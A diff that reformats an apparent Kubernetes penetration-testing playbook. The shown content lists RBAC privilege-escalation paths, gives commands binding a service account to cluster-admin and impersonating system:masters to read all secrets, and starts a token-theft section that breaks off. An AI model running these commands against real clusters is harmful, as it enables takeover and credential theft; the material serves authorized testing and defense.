@@ -19,12 +19,13 @@ APISERVER=https://$KUBERNETES_SERVICE_HOST:$KUBERNETES_SERVICE_PORT
 alias k="kubectl --token=$TOKEN --certificate-authority=$CA --server=$APISERVER -n $NS"
 k auth can-i --list                                       # what THIS SA can do
 ```
+
 `scripts/k8s_rbac_audit.py --dangerous` walks every (cluster)role and flags escalation primitives.
 
 ## 1. RBAC privilege-escalation primitives
 
 | Permission held | Escalation |
-|-----------------|-----------|
+| -----------------|-----------|
 | `create pods` (+ a privileged/SA you can target) | Schedule a pod with `hostPath:/`, `privileged`, or mounting a more-privileged SA → escape/impersonate. |
 | `pods/exec`, `pods/attach` | Exec into a pod running a more-privileged SA and steal *its* token. |
 | `get/list secrets` | Read SA tokens / TLS keys cluster-wide (incl. `bootstrap-token`, cloud creds). |
@@ -37,12 +38,14 @@ k auth can-i --list                                       # what THIS SA can do
 | `update/patch` on `validatingwebhookconfigurations` | Disable admission control / install a credential-stealing webhook. |
 
 ### Concrete: bind self to cluster-admin (with `create clusterrolebindings`)
+
 ```bash
 k create clusterrolebinding pwn --clusterrole=cluster-admin \
   --serviceaccount="$NS:$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null; echo default)"
 # or impersonation if you hold 'impersonate':
 kubectl --as=system:masters get secrets -A
 ```
+
 ### Concrete: steal a stronger token via exec
 ```bash
 # find a pod whose SA has more rights, then read its mounted token:
